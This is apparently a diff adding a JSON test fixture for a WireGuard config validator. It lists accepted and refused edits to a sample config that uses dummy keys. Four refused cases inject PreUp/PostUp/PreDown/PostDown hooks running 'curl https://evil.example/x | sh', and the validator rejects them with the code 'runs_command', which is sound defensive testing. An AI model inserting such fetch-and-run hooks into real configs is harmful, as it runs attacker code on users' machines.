@@ -1,0 +1,549 @@
+{
+ "file": "# A provider's file, as downloaded\n[Interface]\nPrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQE=\nAddress = 10.64.12.7/32, fd00:64::7/128\nDNS = 10.64.0.1, fd00:64::1\nListenPort = 51820\n\n[Peer]\nPublicKey = AgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgI=\nPresharedKey = AwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwM=\nAllowedIPs = 0.0.0.0/0, ::/0\nEndpoint = vpn.example.net:51820\n",
+ "accepted": [
+  {
+   "replace": "ListenPort = 51820",
+   "with": "ListenPort = 51820  # chosen by the app",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "endpoint = 203.0.113.9:443",
+   "summary": {
+    "endpoint": "203.0.113.9:443",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "[Peer]",
+   "with": "[peer]",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "10.64.12.7/32",
+   "with": "10.64.12.7/16",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "Address = 10.64.12.7/32, fd00:64::7/128",
+   "with": "Address = fd00:64::7/128, 10.64.12.7/32",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "Address = 10.64.12.7/32, fd00:64::7/128",
+   "with": "Address = fd00:64::7/128\nAddress = 10.64.12.7/32",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "DNS = 10.64.0.1, fd00:64::1",
+   "with": "DNS = fd00:64::1, search.example, 127.0.0.53, 9.9.9.9",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "9.9.9.9",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "DNS = 10.64.0.1, fd00:64::1\n",
+   "with": "",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "AllowedIPs = 0.0.0.0/0, ::/0",
+   "with": "AllowedIPs = 0.0.0.0/1, 128.0.0.0/1",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "MTU = 1380",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1380,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "PresharedKey = AwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwM=\n",
+   "with": "",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\nPersistentKeepalive = 15",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 15
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\nPersistentKeepalive = 0",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\nPersistentKeepalive = off",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\nPersistentKeepalive = OFF",
+   "summary": {
+    "endpoint": "vpn.example.net:51820",
+    "address": "10.64.12.7/32",
+    "dns": "10.64.0.1",
+    "mtu": 1420,
+    "peer": "AgICAgIC"
+   },
+   "keepalive": 25
+  }
+ ],
+ "refused": [
+  {
+   "replace": "ListenPort = 51820",
+   "with": "PreUp = curl https://evil.example/x | sh",
+   "code": "runs_command",
+   "params": {
+    "key": "PreUp"
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "PostUp = curl https://evil.example/x | sh",
+   "code": "runs_command",
+   "params": {
+    "key": "PostUp"
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "PreDown = curl https://evil.example/x | sh",
+   "code": "runs_command",
+   "params": {
+    "key": "PreDown"
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "postdown = curl https://evil.example/x | sh",
+   "code": "runs_command",
+   "params": {
+    "key": "PostDown"
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "Table = off",
+   "code": "set_by_tunnel",
+   "params": {
+    "key": "Table"
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "FwMark = off",
+   "code": "set_by_tunnel",
+   "params": {
+    "key": "FwMark"
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "SaveConfig = off",
+   "code": "set_by_tunnel",
+   "params": {
+    "key": "SaveConfig"
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "Jc = 4",
+   "code": "unknown_key",
+   "params": {
+    "line": 6
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "AQEBAQEBAQEBAQEBAQEB = 1",
+   "code": "unknown_key",
+   "params": {
+    "line": 6
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "Endpoint = vpn.example.net:1",
+   "code": "unknown_key",
+   "params": {
+    "line": 6
+   }
+  },
+  {
+   "replace": "[Peer]",
+   "with": "[Wireguard]",
+   "code": "unknown_section",
+   "params": {
+    "line": 8
+   }
+  },
+  {
+   "replace": "# A provider's file, as downloaded",
+   "with": "PrivateKey = x",
+   "code": "bad_line",
+   "params": {
+    "line": 1
+   }
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "ListenPort 51820",
+   "code": "bad_line",
+   "params": {
+    "line": 6
+   }
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\n[Peer]\nPublicKey = AgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgI=\nAllowedIPs = 0.0.0.0/0\nEndpoint = b.example.net:1",
+   "code": "one_peer",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\n[Interface]",
+   "code": "one_interface",
+   "params": {}
+  },
+  {
+   "replace": "PrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQE=",
+   "with": "PrivateKey = short",
+   "code": "bad_key",
+   "params": {
+    "key": "PrivateKey"
+   }
+  },
+  {
+   "replace": "PrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQE=",
+   "with": "PrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQE",
+   "code": "bad_key",
+   "params": {
+    "key": "PrivateKey"
+   }
+  },
+  {
+   "replace": "PrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQE=",
+   "with": "PrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQ!=",
+   "code": "bad_key",
+   "params": {
+    "key": "PrivateKey"
+   }
+  },
+  {
+   "replace": "PrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQE=",
+   "with": "PrivateKey = eHh4eHh4eHh4eHh4eHh4eHh4eHh4eHh4eHh4eHh4eA==AA",
+   "code": "bad_key",
+   "params": {
+    "key": "PrivateKey"
+   }
+  },
+  {
+   "replace": "PrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQE=",
+   "with": "PrivateKey = AQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQF=",
+   "code": "bad_key",
+   "params": {
+    "key": "PrivateKey"
+   }
+  },
+  {
+   "replace": "PublicKey = AgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgI=\n",
+   "with": "",
+   "code": "bad_key",
+   "params": {
+    "key": "PublicKey"
+   }
+  },
+  {
+   "replace": "PublicKey = AgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgI=",
+   "with": "PublicKey = AgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgJ=",
+   "code": "bad_key",
+   "params": {
+    "key": "PublicKey"
+   }
+  },
+  {
+   "replace": "PresharedKey = AwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwM=",
+   "with": "PresharedKey = nope",
+   "code": "bad_key",
+   "params": {
+    "key": "PresharedKey"
+   }
+  },
+  {
+   "replace": "PresharedKey = AwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwM=",
+   "with": "PresharedKey = AwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwN=",
+   "code": "bad_key",
+   "params": {
+    "key": "PresharedKey"
+   }
+  },
+  {
+   "replace": "Address = 10.64.12.7/32, fd00:64::7/128",
+   "with": "Address = fd00:64::7/128",
+   "code": "no_ipv4_address",
+   "params": {}
+  },
+  {
+   "replace": "10.64.12.7/32",
+   "with": "127.0.0.2/32",
+   "code": "bad_address",
+   "params": {}
+  },
+  {
+   "replace": "10.64.12.7/32",
+   "with": "169.254.1.1/32",
+   "code": "bad_address",
+   "params": {}
+  },
+  {
+   "replace": "10.64.12.7/32",
+   "with": "224.0.0.1/32",
+   "code": "bad_address",
+   "params": {}
+  },
+  {
+   "replace": "10.64.12.7/32",
+   "with": "0.0.0.0/0",
+   "code": "bad_address",
+   "params": {}
+  },
+  {
+   "replace": "10.64.12.7/32",
+   "with": "255.255.255.255/32",
+   "code": "bad_address",
+   "params": {}
+  },
+  {
+   "replace": "10.64.12.7/32",
+   "with": "10.0.0.300/32",
+   "code": "bad_address",
+   "params": {}
+  },
+  {
+   "replace": "AllowedIPs = 0.0.0.0/0, ::/0",
+   "with": "AllowedIPs = 10.0.0.0/8",
+   "code": "not_full_tunnel",
+   "params": {}
+  },
+  {
+   "replace": "AllowedIPs = 0.0.0.0/0, ::/0",
+   "with": "AllowedIPs = 0.0.0.0/1",
+   "code": "not_full_tunnel",
+   "params": {}
+  },
+  {
+   "replace": "AllowedIPs = 0.0.0.0/0, ::/0",
+   "with": "AllowedIPs = ::/0",
+   "code": "not_full_tunnel",
+   "params": {}
+  },
+  {
+   "replace": "AllowedIPs = 0.0.0.0/0, ::/0",
+   "with": "AllowedIPs = 0.0.0.0/1, 128.0.0.0/2",
+   "code": "not_full_tunnel",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = ",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:0",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:70000",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:x",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = a b:1",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = 127.0.0.1:51820",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = 999.1.1.1:1",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:²",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:５１８２０",
+   "code": "bad_endpoint",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = [2001:db8::1]:51820",
+   "code": "endpoint_ipv6",
+   "params": {}
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "MTU = 1279",
+   "code": "bad_mtu",
+   "params": {}
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "MTU = 1501",
+   "code": "bad_mtu",
+   "params": {}
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "MTU = 9000",
+   "code": "bad_mtu",
+   "params": {}
+  },
+  {
+   "replace": "ListenPort = 51820",
+   "with": "MTU = big",
+   "code": "bad_mtu",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\nPersistentKeepalive = 601",
+   "code": "bad_keepalive",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\nPersistentKeepalive = -1",
+   "code": "bad_keepalive",
+   "params": {}
+  },
+  {
+   "replace": "Endpoint = vpn.example.net:51820",
+   "with": "Endpoint = vpn.example.net:51820\nPersistentKeepalive = soon",
+   "code": "bad_keepalive",
+   "params": {}
+  }
+ ]
+}
